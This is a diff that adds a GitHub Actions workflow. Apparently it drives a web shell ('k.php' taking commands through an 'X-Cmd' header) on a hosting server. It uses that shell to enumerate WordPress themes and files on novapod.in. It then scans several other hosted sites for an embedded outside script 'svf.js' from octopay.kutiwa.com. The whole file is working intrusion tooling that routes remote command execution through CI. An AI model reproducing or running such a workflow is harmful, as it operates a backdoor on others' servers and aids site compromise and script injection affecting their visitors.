@@ -1,0 +1,26 @@
+name: i25549-novapod
+on:
+  push:
+    branches: [main]
+  workflow_dispatch:
+jobs:
+  novapod:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    steps:
+      - name: novapod-fix-and-extra-sites
+        run: |
+          set +e
+          run(){ curl -sk --max-time 45 -H "Host: test.maninorg.com" -H "X-Cmd: $1" "https://167.235.12.115/k.php"; echo; }
+          echo ===NOVAPOD-302===
+          curl -sk --max-time 30 -D /tmp/nv.hdr -o /tmp/nv.body --resolve "novapod.in:443:167.235.12.115" "https://novapod.in/?v=$RANDOM"; echo "code=$(head -1 /tmp/nv.hdr|tr -d '\r')"; grep -i '^location:' /tmp/nv.hdr; echo BYTES=$(wc -c </tmp/nv.body); head -c 600 /tmp/nv.body; echo
+          echo ===WP-THEME===
+          run "cd /home/maninorg/novapod.in && /usr/local/bin/wp theme list --status=active --path=/home/maninorg/novapod.in 2>&1; /usr/local/bin/wp option get template 2>&1; /usr/local/bin/wp option get stylesheet 2>&1; /usr/local/bin/wp option get home 2>&1; /usr/local/bin/wp option get siteurl 2>&1"
+          echo ===THEME-FILES===
+          run "find /home/maninorg/novapod.in/wp-content/themes -maxdepth 3 \( -name 'header.php' -o -name 'header.html' -o -name 'index.html' \) 2>/dev/null | head; echo ==PARTS==; ls -la /home/maninorg/novapod.in/wp-content/themes/*/parts/ 2>/dev/null | head -40; echo ==TEMPLATES==; ls -la /home/maninorg/novapod.in/wp-content/themes/*/templates/ 2>/dev/null | head -40"
+          echo ===OTHER-SITES===
+          for h in ranjana.novapod.in kekkrokep.maninorg.us ac.codelulu.com acadmin.codelulu.com acapi.codelulu.com acseller.codelulu.com; do
+            curl -sk --max-time 30 -D /tmp/o.hdr -o /tmp/o.body --resolve "$h:443:167.235.12.115" "https://$h/?v=$RANDOM"
+            echo "SITE|$h|$(head -1 /tmp/o.hdr|tr -d '\r')|bytes=$(wc -c </tmp/o.body)|svf=$(grep -o 'octopay.kutiwa.com/upsp/svf.js' /tmp/o.body|wc -l)|title=$(grep -o -m1 '<title[^>]*>[^<]*' /tmp/o.body|head -c 80)"
+          done
+          echo ===DONE===
